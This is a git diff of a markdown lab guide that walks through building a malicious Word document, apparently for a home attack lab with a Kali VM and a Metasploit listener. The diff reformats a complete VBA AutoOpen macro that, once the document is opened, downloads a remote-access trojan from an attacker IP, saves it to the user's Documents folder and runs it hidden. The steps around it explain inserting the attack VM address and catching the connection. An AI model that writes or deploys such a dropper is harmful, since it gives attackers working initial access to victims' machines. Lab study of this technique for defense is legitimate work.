@@ -111,14 +111,70 @@ New-NetFirewallRule -DisplayName "Allow Kali IP Through" -Protocol ICMPv4 -IcmpT
 1. Open Word and navigate to **View \> Macros \> View Macros**  
 2. Enter "AutoOpen" as the Macro Name and click **Create**
 
-![][image1]
+<img width="1121" height="850" alt="image" src="https://github.com/user-attachments/assets/dd98b078-4a9c-436d-89a6-443a05d6cb04" />
 
 3. In the VBA editor, delete the default content and paste the provided macro code
 
-![][image2]
+<img width="1124" height="827" alt="image" src="https://github.com/user-attachments/assets/8808951e-96d2-4594-994b-3a9db54dc174" />
 
-| Sub AutoOpen()     Dim objShell As Object     Dim objHTTP As Object     Dim objStream As Object     Dim strPath As String     Dim strURL As String          ' \--- CONFIGURATION \---     ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME     strURL \= "http\://YOUR\_ACTUAL\_IP:PORT/RAT.exe"     strPath \= Environ("USERPROFILE") & "\\Documents\\launcher.exe"     ' \---------------------     ' 1\. Validate URL     If InStr(strURL, "YOUR\_ACTUAL\_IP") \> 0 Then         MsgBox "ERROR: You must replace YOUR\_ACTUAL\_IP with your real IP address.", vbCritical         Exit Sub     End If          On Error GoTo ErrHandler          ' 2\. Download File     Set objHTTP \= CreateObject("MSXML2.XMLHTTP")     objHTTP.Open "GET", strURL, False     objHTTP.Send          If objHTTP.Status \<\> 200 Then         MsgBox "Download Failed. HTTP Status: " & objHTTP.Status, vbCritical         Exit Sub     End If          ' 3\. Save File     Set objStream \= CreateObject("ADODB.Stream")     objStream.Type \= 1 ' adTypeBinary     objStream.Open     objStream.Write objHTTP.ResponseBody     objStream.Position \= 0     objStream.SaveToFile strPath, 2 ' adSaveCreateOverWrite     objStream.Close          ' 4\. Verify File Exists     If Dir(strPath) \= "" Then         MsgBox "CRITICAL: File was not saved to disk.", vbCritical         Exit Sub     End If          ' 5\. Run File     Set objShell \= CreateObject("WScript.Shell")     ' Use cmd /c to ensure proper batch execution     objShell.Run "cmd /c """ & strPath & """", 0, False          Exit Sub ErrHandler:     MsgBox "ERROR " & Err.Number & ": " & Err.Description, vbCritical End Sub  |
-| :---- |
+
+```vb
+Sub AutoOpen()
+    Dim objShell As Object
+    Dim objHTTP As Object
+    Dim objStream As Object
+    Dim strPath As String
+    Dim strURL As String
+
+    ' --- CONFIGURATION ---
+    ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
+    strURL = "http://YOUR_ACTUAL_IP:PORT/RAT.exe"
+    strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
+    ' ---------------------
+
+    ' 1. Validate URL
+    If InStr(strURL, "YOUR_ACTUAL_IP") > 0 Then
+        MsgBox "ERROR: You must replace YOUR_ACTUAL_IP with your real IP address.", vbCritical
+        Exit Sub
+    End If
+
+    On Error GoTo ErrHandler
+
+    ' 2. Download File
+    Set objHTTP = CreateObject("MSXML2.XMLHTTP")
+    objHTTP.Open "GET", strURL, False
+    objHTTP.Send
+
+    If objHTTP.Status <> 200 Then
+        MsgBox "Download Failed. HTTP Status: " & objHTTP.Status, vbCritical
+        Exit Sub
+    End If
+
+    ' 3. Save File
+    Set objStream = CreateObject("ADODB.Stream")
+    objStream.Type = 1 ' adTypeBinary
+    objStream.Open
+    objStream.Write objHTTP.ResponseBody
+    objStream.Position = 0
+    objStream.SaveToFile strPath, 2 ' adSaveCreateOverWrite
+    objStream.Close
+
+    ' 4. Verify File Exists
+    If Dir(strPath) = "" Then
+        MsgBox "CRITICAL: File was not saved to disk.", vbCritical
+        Exit Sub
+    End If
+
+    ' 5. Run File
+    Set objShell = CreateObject("WScript.Shell")
+    objShell.Run "cmd /c """ & strPath & """", 0, False
+
+    Exit Sub
+
+ErrHandler:
+    MsgBox "ERROR " & Err.Number & ": " & Err.Description, vbCritical
+End Sub
+```
 
 4. Replace the placeholder IP address (**YOUR\_ACTUAL\_IP**) with the IP address of your attack VM  
 5. Set up your Metasploit listener to receive the connection  
